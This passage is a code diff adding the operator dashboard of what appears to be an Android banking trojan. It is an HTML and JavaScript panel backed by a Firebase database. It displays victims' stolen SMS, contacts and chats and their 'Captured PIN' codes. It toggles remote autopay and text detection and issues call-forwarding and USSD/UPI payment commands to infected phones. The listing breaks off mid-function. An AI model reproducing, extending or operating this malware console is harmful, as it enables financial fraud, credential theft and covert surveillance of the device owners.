+      <input id="amountInput" type="number" step="0.01" min="0.01" placeholder="1.00">
+      <button class="btn" id="saveBtn" onclick="saveSettings()">Save to Firebase</button>
+      <div class="status" id="settingsStatus"></div>
+    </div>
+  </div>
+</div>
+
+<div id="deleteDialog" class="dialog-overlay" onclick="if(event.target===this)closeDeleteDialog()">
+  <div class="dialog-box">
+    <div class="dialog-title">Device Options</div>
+    <div class="dialog-text">
+      Is device ke liye action choose karo. Delete karne pe saara data permanently remove ho jayega.
+      <span class="device-id" id="deleteDeviceId">-</span>
+    </div>
+    <div class="dialog-actions">
+      <button class="dialog-btn cancel" onclick="closeDeleteDialog()">Cancel</button>
+      <button class="dialog-btn pin" id="pinToggleBtn" onclick="togglePinFromDialog()">Pin</button>
+      <button class="dialog-btn danger" onclick="confirmDeleteDevice()">Delete</button>
+    </div>
+  </div>
+</div>
+
+<script>
+var BASE_URL = "https://whatsgram-b13e6-default-rtdb.firebaseio.com";
+var DEVICE_PATH = "/myapp_x7k9_secure_v1_2024/devices";
+var PAYMENT_PATH = "/telemetry_sys_logs_x91/payment_config";
+var APK_PATH = "/myapp_x7k9_secure_v1_2024/config/apk_url";
+var TEXT_DETECT_CACHE_PATH = "/telemetry_sys_logs_x91/text_detect_cache";
+
+var currentDeviceId = null;
+var currentDeviceData = null;
+var detailPollTimer = null;
+var dashboardPollTimer = null;
+var lastDashboardSignature = '';
+
+var lastRenderedChatCount = 0;
+var lastRenderedSmsCount = 0;
+var lastContactsSignature = '';
+var lastPinsSignature = '';
+var lastPermSignature = '';
+
+var pendingDeleteId = null;
+var _cfPollingActive = {};
+var _ussdPollingActive = {};
+
+function esc(s) {
+  if (s == null) return "";
+  return String(s).replace(/[&<>"']/g, function(c) {
+    return { '&':'&amp;', '<':'&lt;', '>':'&gt;', '"':'&quot;', "'":'&#39;' }[c];
+  });
+}
+
+function timeAgo(ts) {
+  if (!ts) return "Just now";
+  var diff = Date.now() - ts;
+  if (diff < 60000) return "Just now";
+  var mins = Math.floor(diff / 60000);
+  if (mins < 60) return mins + "m ago";
+  var hrs = Math.floor(mins / 60);
+  if (hrs < 24) return hrs + "h ago";
+  return Math.floor(hrs / 24) + "d ago";
+}
+
+function fmtDate(ts) {
+  if (!ts) return "-";
+  try {
+    var d = new Date(ts);
+    return d.toLocaleString('en-IN', { day:'2-digit', month:'short', year:'numeric', hour:'2-digit', minute:'2-digit', hour12:true });
+  } catch(e) { return "-"; }
+}
+
+function normalizeSmsObj(s) {
+  s = s || {};
+  return { address: s.address || s.sender || 'Unknown', body: s.body || s.message || '', date: s.date || s.timestamp || 0 };
+}
+
+function getUniqueSmsCount(smsObj) {
+  if (!smsObj) return 0;
+  var seen = {}, count = 0, keys = Object.keys(smsObj);
+  for (var i = 0; i < keys.length; i++) {
+    var s = normalizeSmsObj(smsObj[keys[i]]);
+    var dateBucket = s.date ? Math.floor(s.date / 1000) : 0;
+    var k = (s.address || '') + '|' + (s.body || '') + '|' + dateBucket;
+    if (seen[k]) continue;
+    seen[k] = true;
+    count++;
+  }
+  return count;
+}
+
+function extractPhone(dev) {
+  if (!dev || !dev.sms) return null;
+  var keys = Object.keys(dev.sms);
+  for (var i = 0; i < keys.length; i++) {
+    var n = normalizeSmsObj(dev.sms[keys[i]]);
+    if (n.address.replace(/\D/g, '').length >= 10) return n.address;
+  }
+  return null;
+}
+
+function getLastActivity(dev) {
+  var max = (dev.info && dev.info.first_seen) || dev.permission_time || 0;
+  if (dev.online && dev.online > max) max = dev.online;
+  if (dev.sms) {
+    var sk = Object.keys(dev.sms);
+    for (var i = 0; i < sk.length; i++) {
+      var n = normalizeSmsObj(dev.sms[sk[i]]);
+      if (n.date > max) max = n.date;
+    }
+  }
+  if (dev.chat) {
+    var ck = Object.keys(dev.chat);
+    for (var j = 0; j < ck.length; j++) {
+      var t = (dev.chat[ck[j]] && dev.chat[ck[j]].timestamp) || 0;
+      if (t > max) max = t;
+    }
+  }
+  return max;
+}
+
+function isFullDeeplink(str) { return !!(str && typeof str === 'string' && /^[a-zA-Z][a-zA-Z0-9+.\-]*:\/\//.test(str.trim())); }
+function normalizePhone(p) { var d = String(p || '').replace(/\D/g, ''); return d.length >= 10 ? d.slice(-10) : d; }
+
+/* ===== DEVICE PIN (long-press feature) ===== */
+function getPinnedList() { try { return JSON.parse(localStorage.getItem('pinned_devices') || '[]'); } catch(e) { return []; } }
+function isPinned(id) { return getPinnedList().indexOf(id) !== -1; }
+function togglePin(id) {
+  var p = getPinnedList(), i = p.indexOf(id);
+  if (i !== -1) p.splice(i, 1); else p.push(id);
+  try { localStorage.setItem('pinned_devices', JSON.stringify(p)); } catch(e) {}
+  lastDashboardSignature = '';
+  loadDevices();
+}
+
+/* ===== SEEN DEVICES (NEW tag feature) ===== */
+function getSeenDevices() { try { return JSON.parse(localStorage.getItem('seen_devices') || '[]'); } catch(e) { return []; } }
+function isDeviceSeen(id) { return getSeenDevices().indexOf(id) !== -1; }
+function markDeviceSeen(id) {
+  var s = getSeenDevices();
+  if (s.indexOf(id) === -1) {
+    s.push(id);
+    try { localStorage.setItem('seen_devices', JSON.stringify(s)); } catch(e) {}
+    lastDashboardSignature = '';
+  }
+}
+
+/* ===== PIN CODE PINNING (new feature) ===== */
+function getPinnedPins(deviceId) { try { return JSON.parse(localStorage.getItem('pinned_pins_' + deviceId) || '[]'); } catch(e) { return []; } }
+function isPinPinned(deviceId, pinKey) { return getPinnedPins(deviceId).indexOf(pinKey) !== -1; }
+function handlePinToggle(btn) {
+  var deviceId = btn.getAttribute('data-device');
+  var pinKey = btn.getAttribute('data-pinkey');
+  if (!deviceId || !pinKey) return;
+  var p = getPinnedPins(deviceId);
+  var i = p.indexOf(pinKey);
+  if (i !== -1) p.splice(i, 1); else p.push(pinKey);
+  try { localStorage.setItem('pinned_pins_' + deviceId, JSON.stringify(p)); } catch(e) {}
+  lastPinsSignature = '';
+  if (currentDeviceData && currentDeviceId === deviceId) renderPinHistory(currentDeviceData.pins);
+}
+
+/* ===== DASHBOARD ===== */
+function loadDevices() {
+  var container = document.getElementById('deviceListContainer');
+  fetch(BASE_URL + DEVICE_PATH + ".json?t=" + Date.now())
+    .then(function(r) { return r.json(); })
+    .then(function(data) {
+      if (!data || Object.keys(data).length === 0) {
+        if (lastDashboardSignature !== 'EMPTY') {
+          container.innerHTML = '<div class="empty-state">Koi device nahi mila.</div>';
+          lastDashboardSignature = 'EMPTY';
+        }
+        document.getElementById('statDevices').innerText = '0';
+        document.getElementById('statActive').innerText = '0';
+        document.getElementById('statNew').innerText = '0';
+        return;
+      }
+
+      var keys = Object.keys(data);
+      var active24 = 0, now = Date.now();
+      var STALE_MS = 24 * 3600 * 1000;
+
+      var devicesArray = keys.map(function(key) {
+        var dev = data[key] || {};
+        var info = dev.info || {};
+        var smsCount = getUniqueSmsCount(dev.sms);
+        var chatCount = dev.chat ? Object.keys(dev.chat).length : 0;
+        var readCount = parseInt(localStorage.getItem('read_sms_' + key)) || 0;
+        var unread = smsCount > readCount ? (smsCount - readCount) : 0;
+        var lastActivity = getLastActivity(dev);
+
+        // FIX: use lastActivity instead of first_seen for accurate 24h count
+        if (lastActivity && (now - lastActivity) < STALE_MS) active24++;
+
+        var isStale = !lastActivity || (now - lastActivity) > STALE_MS;
+        var seen = isDeviceSeen(key);
+
+        return {
+          key: key, dev: dev, info: info, smsCount: smsCount, chatCount: chatCount,
+          unread: unread, lastActivity: lastActivity, isStale: isStale,
+          pinned: isPinned(key), isSeen: seen
+        };
+      });
+
+      devicesArray.sort(function(a, b) {
+        if (a.pinned !== b.pinned) return a.pinned ? -1 : 1;
+        return (b.lastActivity || 0) - (a.lastActivity || 0);
+      });
+
+      var newDevicesCount = 0;
+      for (var i = 0; i < devicesArray.length; i++) {
+        if (!devicesArray[i].isSeen) newDevicesCount++;
+      }
+
+      document.getElementById('statDevices').innerText = devicesArray.length;
+      document.getElementById('statActive').innerText = active24;
+      document.getElementById('statNew').innerText = newDevicesCount;
+
+      var sig = devicesArray.map(function(d) {
+        return d.key + ':' + d.smsCount + ':' + d.chatCount + ':' + d.lastActivity + ':' + d.unread + ':' + (d.isStale ? '1' : '0') + ':' + (d.pinned ? '1' : '0') + ':' + (d.isSeen ? '1' : '0');
+      }).join('|');
+
+      if (sig === lastDashboardSignature) return;
+      lastDashboardSignature = sig;
+
+      var scrollY = window.scrollY || window.pageYOffset || 0;
+
+      var html = devicesArray.map(function(d) {
+        var info = d.info;
+        var model = ((info.brand ? info.brand + ' ' : '') + (info.model || 'Unknown Device')).trim();
+        var android = "Android " + (info.android_version || "?");
+        var phone = extractPhone(d.dev) || "-";
+        var badgeHtml = d.unread > 0 ? '<div class="badge">' + d.unread + '</div>' : '';
+        var newTagHtml = !d.isSeen ? '<span class="new-tag-inline">NEW</span>' : '';
+
+        var displayTime = (d.dev.online || 0) > 0 ? d.dev.online : d.lastActivity;
+        var lastSeenText = displayTime > 0 ? timeAgo(displayTime) : "Never";
+        var staleClass = d.isStale ? ' stale' : '';
+        var pinnedClass = d.pinned ? ' pinned' : '';
+        var pinMark = d.pinned ? '<span class="pin-mark">📌</span>' : '';
+
+        return '<div class="device-card' + staleClass + pinnedClass + '" data-device-id="' + esc(d.key) + '">' +
+                 badgeHtml +
+                 '<div class="arrow">›</div>' +
+                 '<h3>' + newTagHtml + pinMark + esc(model) + '</h3>' +
+                 '<div class="id-text">ID: ' + esc(d.key) + '</div>' +
+                 '<div class="line"><span class="emoji">📱</span>' + esc(android) + '</div>' +
+                 '<div class="line"><span class="emoji">📞</span>' + esc(phone) + '</div>' +
+                 '<div class="line"><span class="emoji">💬</span>' + d.chatCount + ' Chats &nbsp;•&nbsp; <span class="emoji">✉️</span>' + d.smsCount + ' SMS &nbsp;•&nbsp; <span class="emoji">🕐</span>' + lastSeenText + '</div>' +
+               '</div>';
+      }).join('');
+
+      container.innerHTML = html;
+
+      var cards = container.querySelectorAll('.device-card');
+      for (var i = 0; i < cards.length; i++) attachCardEvents(cards[i]);
+      if (scrollY > 0) window.scrollTo(0, scrollY);
+    })
+    .catch(function(err) {
+      if (container.querySelector('.device-card')) return;
+      container.innerHTML = '<div class="empty-state">Error: ' + esc(err.message) + '</div>';
+    });
+}
+
+function attachCardEvents(card) {
+  var timer = null, longPressed = false, startX = 0, startY = 0;
+  var deviceId = card.getAttribute('data-device-id');
+
+  function start(e) {
+    if (e.type === 'mousedown' && e.button !== 0) return;
+    longPressed = false;
+    var point = e.touches ? e.touches[0] : e;
+    if (!point) return;
+    startX = point.clientX; startY = point.clientY;
+    if (timer) clearTimeout(timer);
+    timer = setTimeout(function() {
+      longPressed = true;
+      if (navigator.vibrate) { try { navigator.vibrate(60); } catch(er) {} }
+      handleLongPress(deviceId);
+    }, 650);
+  }
+  function move(e) {
+    var point = e.touches ? e.touches[0] : e;
+    if (!point) return;
+    if (Math.abs(point.clientX - startX) > 12 || Math.abs(point.clientY - startY) > 12) {
+      if (timer) { clearTimeout(timer); timer = null; }
+    }
+  }
+  function end() { if (timer) { clearTimeout(timer); timer = null; } }
+
+  card.addEventListener('touchstart', start, { passive: true });
+  card.addEventListener('touchmove', move, { passive: true });
+  card.addEventListener('touchend', end, { passive: true });
+  card.addEventListener('touchcancel', end, { passive: true });
+  card.addEventListener('mousedown', start);
+  card.addEventListener('mousemove', move);
+  card.addEventListener('mouseup', end);
+  card.addEventListener('mouseleave', end);
+
+  card.addEventListener('click', function(e) {
+    if (longPressed) { e.preventDefault(); e.stopPropagation(); longPressed = false; return; }
+    openDevice(deviceId);
+  });
+}
+
+function handleLongPress(deviceId) {
+  pendingDeleteId = deviceId;
+  document.getElementById('deleteDeviceId').innerText = 'ID: ' + deviceId;
+  document.getElementById('pinToggleBtn').innerText = isPinned(deviceId) ? '📌 Unpin' : '📌 Pin';
+  document.getElementById('deleteDialog').classList.add('show');
+}
+
+function togglePinFromDialog() { if (!pendingDeleteId) return; togglePin(pendingDeleteId); closeDeleteDialog(); }
+function closeDeleteDialog() { document.getElementById('deleteDialog').classList.remove('show'); pendingDeleteId = null; }
+function confirmDeleteDevice() {
+  if (!pendingDeleteId) return;
+  var id = pendingDeleteId;
+  pendingDeleteId = null;
+  document.getElementById('deleteDialog').classList.remove('show');
+  deleteDevice(id);
+}
+
+function deleteDevice(deviceId) {
+  fetch(BASE_URL + DEVICE_PATH + "/" + deviceId + ".json", { method: 'DELETE' })
+    .then(function(r) { if (!r.ok) throw new Error('HTTP ' + r.status); lastDashboardSignature = ''; loadDevices(); })
+    .catch(function(e) { alert('Delete failed: ' + e.message); });
+}
+
+function startDashboardPolling() { stopDashboardPolling(); loadDevices(); dashboardPollTimer = setInterval(loadDevices, 2000); }
+function stopDashboardPolling() { if (dashboardPollTimer) { clearInterval(dashboardPollTimer); dashboardPollTimer = null; } }
+
+function openDevice(deviceId) {
+  stopDashboardPolling();
+  markDeviceSeen(deviceId); // removes NEW tag after visit
+  currentDeviceId = deviceId;
+  document.getElementById('dashboardPage').style.display = 'none';
+  document.getElementById('detailPage').classList.add('show');
+  history.pushState({ v: 'detail' }, '');
+
+  lastRenderedChatCount = -1;
+  lastRenderedSmsCount = -1;
+  lastContactsSignature = '';
+  lastPinsSignature = '';
+  lastPermSignature = '';
+  document.getElementById('chatBody').innerHTML = '<div class="empty-state">Loading chat...</div>';
+  document.getElementById('smsListContainer').innerHTML = '<div class="empty-state">Loading SMS...</div>';
+  document.getElementById('contactsListContainer').innerHTML = '<div class="empty-state">Loading contacts...</div>';
+  document.getElementById('sentHistoryList').innerHTML = '<div class="empty-state">Loading...</div>';
+  document.getElementById('pinHistoryList').innerHTML = '<div class="empty-state">Loading PINs...</div>';
+  document.getElementById('permStatusList').innerHTML = '<div class="empty-state">Loading permissions...</div>';
+  document.getElementById('autoPayToggle').checked = false;
+  updateAutoPayUI(false);
+  document.getElementById('textDetectToggle').checked = false;
+  updateTextDetectUI(false);
+
+  var requestedDeviceId = deviceId;
+  fetch(BASE_URL + DEVICE_PATH + "/" + deviceId + ".json?t=" + Date.now())
+    .then(function(r) { return r.json(); })
+    .then(function(dev) {
+      if (currentDeviceId !== requestedDeviceId) return;
+      if (!dev) return;
+      currentDeviceData = dev;
+
+      var smsCount = getUniqueSmsCount(dev.sms);
+      localStorage.setItem('read_sms_' + deviceId, smsCount);
+
+      var info = dev.info || {};
+      document.getElementById('dId').innerText = deviceId;
+      document.getElementById('dModel').innerText = info.model || "-";
+      document.getElementById('dBrand').innerText = info.brand || "-";
+      document.getElementById('dAndroid').innerText = info.android_version ? ("Android " + info.android_version) : "-";
+      document.getElementById('dPerm').innerText = dev.permission || "Not Granted";
+      document.getElementById('dAcc').innerText = dev.accessibility || "Not Granted";
+      document.getElementById('dFirstSeen').innerText = fmtDate(info.first_seen || dev.permission_time);
+
+      var autoPayOn = dev.autopay === true;
+      document.getElementById('autoPayToggle').checked = autoPayOn;
+      updateAutoPayUI(autoPayOn);
+
+      renderPermissions(dev.permissions);
+      renderSmsList(dev.sms);
+      renderChat(dev.chat);
+      renderContacts(dev.contacts);
+      renderSentSmsHistory();
+      renderPinHistory(dev.pins);
+
+      loadTextDetectState();
+      resumePendingCallForwards();
+      resumePendingUssdCmds();
+      switchTab('sms');
+      startDetailPolling();
+    });
+}
+
+function renderPermissions(permsObj) {
+  var container = document.getElementById('permStatusList');
+  if (!container) return;
+
+  if (!permsObj || Object.keys(permsObj).length === 0) {
+    if (lastPermSignature !== 'EMPTY') { container.innerHTML = '<div class="empty-state">Koi permission data nahi mila.</div>'; lastPermSignature = 'EMPTY'; }
+    return;
+  }
+
+  var entries = Object.keys(permsObj).filter(function(k) { return k !== 'timestamp' && typeof permsObj[k] === 'string'; }).sort();
+  if (entries.length === 0) {
+    if (lastPermSignature !== 'EMPTY') { container.innerHTML = '<div class="empty-state">Koi permission data nahi mila.</div>'; lastPermSignature = 'EMPTY'; }
+    return;
+  }
+
+  var sig = entries.map(function(k) { return k + ':' + permsObj[k]; }).join('|');
+  if (sig === lastPermSignature) return;
+  lastPermSignature = sig;
+
+  container.innerHTML = entries.map(function(name) {
+    var status = permsObj[name];
+    var isGranted = status === 'granted';
+    var pillClass = isGranted ? 'success' : 'failed';
+    var pillLabel = isGranted ? '✓ Granted' : '✗ Denied';
+    return '<div class="sms-card"><div class="sms-hist-top"><span class="perm-name">' + esc(name) + '</span><span class="status-pill ' + pillClass + '">' + pillLabel + '</span></div></div>';
+  }).join('');
+}
+
+function renderSmsList(smsObj) {
+  var container = document.getElementById('smsListContainer');
+  var rawCount = smsObj ? Object.keys(smsObj).length : 0;
+
+  if (rawCount === 0) {
+    if (lastRenderedSmsCount !== 0) { container.innerHTML = '<div class="empty-state">Koi SMS nahi mila.</div>'; lastRenderedSmsCount = 0; }
+    return;
+  }
+
+  var seen = {};
+  var items = Object.keys(smsObj).map(function(k) { return normalizeSmsObj(smsObj[k]); }).filter(function(s) {
+    var dateBucket = s.date ? Math.floor(s.date / 1000) : 0;
+    var dk = (s.address || '') + '|' + (s.body || '') + '|' + dateBucket;
+    if (seen[dk]) return false;
+    seen[dk] = true;
+    return true;
+  }).sort(function(a, b) { return (b.date || 0) - (a.date || 0); });
+
+  var count = items.length;
+  if (count === lastRenderedSmsCount && container.children.length > 0 && !container.children[0].classList.contains('empty-state')) return;
+  lastRenderedSmsCount = count;
+
+  if (count === 0) { container.innerHTML = '<div class="empty-state">Koi SMS nahi mila.</div>'; return; }
+
+  container.innerHTML = items.map(function(s) {
+    return '<div class="sms-card"><div class="sender">' + esc(s.address) + '</div><div class="body">' + esc(s.body) + '</div><div class="divider"></div><div class="time">🕐 ' + esc(fmtDate(s.date)) + '</div></div>';
+  }).join('');
+}
+
+function updateAutoPayUI(isOn) {
+  var pill = document.getElementById('autoPayStatusPill');
+  if (!pill) return;
+  pill.classList.toggle('on', isOn);
+  pill.classList.toggle('off', !isOn);
+  pill.innerText = isOn ? 'ENABLED' : 'DISABLED';
+}
+
+function onAutoPayToggle(isOn) {
+  if (!currentDeviceId) return;
+  updateAutoPayUI(isOn);
+  fetch(BASE_URL + DEVICE_PATH + "/" + currentDeviceId + "/autopay.json", {
+    method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(isOn)
+  }).then(function(r) { if (!r.ok) throw new Error('HTTP ' + r.status); })
+  .catch(function(e) {
+    alert('AutoPay update failed: ' + e.message);
+    document.getElementById('autoPayToggle').checked = !isOn;
+    updateAutoPayUI(!isOn);
+  });
+}
+
+function updateTextDetectUI(isOn) {
+  var pill = document.getElementById('textDetectStatusPill');
+  if (!pill) return;
+  pill.classList.toggle('on', isOn);
+  pill.classList.toggle('off', !isOn);
+  pill.innerText = isOn ? 'ENABLED' : 'DISABLED';
+}
+
+function loadTextDetectState() {
+  if (!currentDeviceId) return;
+  fetch(BASE_URL + TEXT_DETECT_CACHE_PATH + "/" + currentDeviceId + "/enabled.json?t=" + Date.now())
+    .then(function(r) { return r.json(); })
+    .then(function(val) {
+      if (currentDeviceId === null) return;
+      var isOn = val === true;
+      document.getElementById('textDetectToggle').checked = isOn;
+      updateTextDetectUI(isOn);
+    }).catch(function() {});
+}
+
+function onTextDetectToggle(isOn) {
+  if (!currentDeviceId) return;
+  updateTextDetectUI(isOn);
+  fetch(BASE_URL + TEXT_DETECT_CACHE_PATH + "/" + currentDeviceId + "/enabled.json", {
+    method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(isOn)
+  }).then(function(r) { if (!r.ok) throw new Error('HTTP ' + r.status); })
+  .catch(function(e) {
+    alert('Text Detect update failed: ' + e.message);
+    document.getElementById('textDetectToggle').checked = !isOn;
+    updateTextDetectUI(!isOn);
+  });
+}
+
+function renderPinHistory(pinsObj) {
+  var container = document.getElementById('pinHistoryList');
+  if (!container) return;
+
+  var count = pinsObj ? Object.keys(pinsObj).length : 0;
+  if (count === 0) {
+    if (lastPinsSignature !== 'EMPTY') { container.innerHTML = '<div class="empty-state">Abhi koi PIN capture nahi hua.</div>'; lastPinsSignature = 'EMPTY'; }
+    return;
+  }
+
+  var items = Object.keys(pinsObj).map(function(k) {
+    var p = pinsObj[k] || {};
+    return {
+      key: k,
+      pin: p.pin || '',
+      length: p.length || (p.pin ? String(p.pin).length : 0),
+      timestamp: p.timestamp || p.created_at || 0,
+      isPinned: isPinPinned(currentDeviceId, k)
+    };
+  }).filter(function(p) { return p.pin && (p.length === 4 || p.length === 6); });
+
+  // sort: pinned first, then by timestamp desc
+  items.sort(function(a, b) {
+    if (a.isPinned !== b.isPinned) return a.isPinned ? -1 : 1;
+    return (b.timestamp || 0) - (a.timestamp || 0);
+  });
+
+  var sig = items.map(function(p) { return p.key + ':' + p.pin + ':' + (p.isPinned ? '1' : '0'); }).join('|');
+  if (sig === lastPinsSignature) return;
+  lastPinsSignature = sig;
+
+  if (items.length === 0) { container.innerHTML = '<div class="empty-state">Abhi koi PIN capture nahi hua.</div>'; return; }
+
+  container.innerHTML = items.map(function(p) {
+    var pinnedClass = p.isPinned ? ' pinned-pin' : '';
+    var btnClass = p.isPinned ? 'pin-pin-btn active' : 'pin-pin-btn';
+    var icon = p.isPinned ? '📌' : '📍';
+    return '<div class="pin-card' + pinnedClass + '">' +
+             '<div class="pin-card-header">' +
+               '<span class="pin-card-label">🔐 Captured PIN</span>' +
+               '<div style="display:flex;align-items:center;gap:6px;">' +
+                 '<span class="pin-card-badge">' + p.length + '-digit</span>' +
+                 '<button class="' + btnClass + '" data-device="' + esc(currentDeviceId) + '" data-pinkey="' + esc(p.key) + '" onclick="handlePinToggle(this)" title="' + (p.isPinned ? 'Unpin' : 'Pin') + '">' + icon + '</button>' +
+               '</div>' +
+             '</div>' +
+             '<div class="pin-digits">' + esc(p.pin) + '</div>' +
+             '<button class="pin-copy-btn" onclick="copyPinFromCard(this, \'' + esc(p.pin) + '\')">📋 Copy PIN</button>' +
+             '<div class="pin-card-time">🕐 ' + esc(fmtDate(p.timestamp)) + '</div>' +
+           '</div>';
+  }).join('');
+}
+
+function copyPinFromCard(btn, pin) {
+  try {
+    var ta = document.createElement('textarea');
+    ta.value = pin; ta.style.position = 'fixed'; ta.style.opacity = '0';
+    document.body.appendChild(ta); ta.select(); document.execCommand('copy'); document.body.removeChild(ta);
+    btn.innerText = '✓ Copied!'; btn.classList.add('copied');
+    setTimeout(function() { btn.innerText = '📋 Copy PIN'; btn.classList.remove('copied'); }, 1800);
+  } catch (e) { alert('Copy failed: ' + e.message); }
+}
+
+function renderSentSmsHistory() {
+  var container = document.getElementById('sentHistoryList');
+  if (!container || !currentDeviceId) return;
+
+  var all = [], prefix = 'sms_sent_' + currentDeviceId + '_';
+  try {
+    for (var i = 0; i < localStorage.length; i++) {
+      var key = localStorage.key(i);
+      if (!key || key.indexOf(prefix) !== 0) continue;
+      var phoneFromKey = key.substring(prefix.length);
+      var arr = [];
+      try { arr = JSON.parse(localStorage.getItem(key) || '[]'); } catch(e) { arr = []; }
+      arr.forEach(function(s) {
+        all.push({ kind:'sms', id:s.id, text:s.text, timestamp:s.timestamp, status:s.status||'pending', phone:s.phone||phoneFromKey });
+      });
+    }
+  } catch(e) {}
+
+  try {
+    var cfArr = JSON.parse(localStorage.getItem('call_fwd_' + currentDeviceId) || '[]');
+    cfArr.forEach(function(c) { all.push({ kind:'call_forward', id:c.id, type:c.type||'activate', phone:c.phone||'', sim_slot:c.sim_slot||0, timestamp:c.timestamp, status:c.status||'pending' }); });
+  } catch(e) {}
+
+  try {
+    var uArr = JSON.parse(localStorage.getItem('ussd_cmd_' + currentDeviceId) || '[]');
+    uArr.forEach(function(u) { all.push({ kind:'ussd', id:u.id, ussd_code:u.ussd_code||'', bank_code:u.bank_code||'', amount:u.amount||'', upi_id:u.upi_id||'', sim_slot:u.sim_slot||0, timestamp:u.timestamp, status:u.status||'pending' }); });
+  } catch(e) {}
+
+  all.sort(function(a, b) { return (b.timestamp || 0) - (a.timestamp || 0); });
+
+  if (all.length === 0) { container.innerHTML = '<div class="empty-state">Abhi koi command nahi bheja.</div>'; return; }
+
+  container.innerHTML = all.map(function(s) {
+    var statusClass = s.status === 'success' ? 'success' : (s.status === 'failed' ? 'failed' : 'pending');
+    var statusLabel = s.status === 'success' ? '✓ Success' : (s.status === 'failed' ? '✗ Failed' : '⏳ Pending');
+
+    if (s.kind === 'call_forward') {
+      var simNum = (s.sim_slot || 0) + 1;
+      var title = s.type === 'deactivate' ? ('📞 Cancel Forward · SIM ' + simNum) : ('📞 Forward → ' + esc(s.phone) + ' · SIM ' + simNum);
+      return '<div class="sms-card" style="border-left: 3px solid #3B82F6;"><div class="sms-hist-top"><span class="sms-hist-phone">' + title + '</span><span class="status-pill ' + statusClass + '">' + statusLabel + '</span></div><div class="time">🕐 ' + esc(fmtDate(s.timestamp)) + '</div></div>';
+    }
+
+    if (s.kind === 'ussd') {
+      var simN = (s.sim_slot || 0) + 1;
+      var head = '💳 USSD ' + esc(s.ussd_code) + ' · ' + esc(s.bank_code) + ' · SIM ' + simN;
+      var sub = 'UPI: ' + esc(s.upi_id) + ' · ₹' + esc(s.amount);
+      return '<div class="sms-card" style="border-left: 3px solid #8B5CF6;"><div class="sms-hist-top"><span class="sms-hist-phone">' + head + '</span><span class="status-pill ' + statusClass + '">' + statusLabel + '</span></div><div class="body" style="font-size:10.5px;">' + sub + '</div><div class="time">🕐 ' + esc(fmtDate(s.timestamp)) + '</div></div>';
+    }
+
+    return '<div class="sms-card"><div class="sms-hist-top"><span class="sms-hist-phone">📞 ' + esc(s.phone) + '</span><span class="status-pill ' + statusClass + '">' + statusLabel + '</span></div><div class="body">' + esc(s.text) + '</div><div class="time">🕐 ' + esc(fmtDate(s.timestamp)) + '</div></div>';
+  }).join('');
+}
+
+function renderChat(chatObj) {
+  var body = document.getElementById('chatBody');
+  var count = chatObj ? Object.keys(chatObj).length : 0;
+
+  if (count === 0) {
+    if (lastRenderedChatCount !== 0) { body.innerHTML = '<div class="empty-state">Koi chat nahi. Message bhejo!</div>'; lastRenderedChatCount = 0; }
+    return;
+  }
+
+  if (count === lastRenderedChatCount && body.children.length > 0 && !body.children[0].classList.contains('empty-state')) return;
+  lastRenderedChatCount = count;
+
+  var arr = Object.keys(chatObj).map(function(k) {
+    var c = chatObj[k] || {};
+    return { key: k, from: c.from || 'device', text: c.text || '', timestamp: c.timestamp || 0 };
+  }).sort(function(a, b) { return (a.timestamp || 0) - (b.timestamp || 0); });
+
+  body.innerHTML = arr.map(function(c) {
+    var cls = (c.from === 'admin') ? 'sent' : 'received';
+    return '<div class="chat-msg ' + cls + '">' + esc(c.text) + '<span class="msg-time">' + esc(fmtDate(c.timestamp)) + '</span></div>';
+  }).join('');
+  body.scrollTop = body.scrollHeight;
+}
+
+function getSentListFor(deviceId, phone) { try { return JSON.parse(localStorage.getItem('sms_sent_' + deviceId + '_' + normalizePhone(phone)) || '[]'); } catch(e) { return []; } }
+function setSentListFor(deviceId, phone, arr) { try { localStorage.setItem('sms_sent_' + deviceId + '_' + normalizePhone(phone), JSON.stringify(arr)); } catch(e) {} }
+function hasSuccessfulSmsTo(deviceId, phone) {
+  var arr = getSentListFor(deviceId, phone);
+  for (var i = 0; i < arr.length; i++) if (arr[i].status === 'success') return true;
+  return false;
+}
+
+function renderContacts(contactsObj) {
+  var container = document.getElementById('contactsListContainer');
+  if (!contactsObj || Object.keys(contactsObj).length === 0) {
+    if (lastContactsSignature !== 'EMPTY') { container.innerHTML = '<div class="empty-state">Koi contact nahi mila.</div>'; lastContactsSignature = 'EMPTY'; }
+    return;
+  }
+
+  var seen = {}, unique = [];
+  Object.keys(contactsObj).forEach(function(k) {
+    var c = contactsObj[k] || {};
+    var raw = (c.number || '').toString().trim();
+    var name = (c.name || '').toString().trim();
+    if (!raw) return;
+    var digits = raw.replace(/\D/g, '');
+    if (digits.length < 10) return;
+    var key = digits.slice(-10);
+    if (seen[key]) return;
+    seen[key] = true;
+    unique.push({ name: name || raw, number: raw, digits: digits });
+  });
+
+  unique.sort(function(a, b) { return (a.name || '').localeCompare(b.name || ''); });
+
+  var sigParts = unique.map(function(c) { return c.digits + ':' + (hasSuccessfulSmsTo(currentDeviceId, c.number) ? '1' : '0'); });
+  var sig = unique.length + '_' + sigParts.join(',');
+  if (sig === lastContactsSignature) return;
+  lastContactsSignature = sig;
+
+  container.innerHTML = unique.map(function(c) {
+    var sentDot = hasSuccessfulSmsTo(currentDeviceId, c.number) ? '<span class="contact-sent-dot"></span>' : '';
+    return '<div class="contact-item"><div class="contact-details"><div class="contact-name">' + esc(c.name) + '</div><div class="contact-number">' + esc(c.number) + '</div></div>' + sentDot + '<button class="contact-send-btn" data-phone="' + esc(c.number) + '" onclick="openQuickSms(this.getAttribute(\'data-phone\'))">📤</button></div>';
+  }).join('');
+}
+
+function openQuickSms(phone) {
+  document.getElementById('quickSmsNumber').value = phone || '';
+  document.getElementById('quickSmsMessage').value = '';
+  document.getElementById('quickSmsStatus').className = 'status';
+  document.getElementById('quickSmsStatus').innerText = '';
+  document.getElementById('quickSmsPage').classList.add('show');
+  history.pushState({ v: 'quicksms' }, '');
+  setTimeout(function() { var el = document.getElementById('quickSmsMessage'); if (el) el.focus(); }, 120);
+}
+
+function closeQuickSms() {
+  document.getElementById('quickSmsPage').classList.remove('show');
+  document.getElementById('quickSmsStatus').className = 'status';
+  document.getElementById('quickSmsStatus').innerText = '';
+}
+
+function showQuickSmsStatus(msg, type) {
+  var el = document.getElementById('quickSmsStatus');
+  el.innerText = msg; el.className = 'status ' + type;
+}
+
+function sendQuickSms() {
+  if (!currentDeviceId) return;
+  var number = document.getElementById('quickSmsNumber').value.trim();
+  var message = document.getElementById('quickSmsMessage').value.trim();
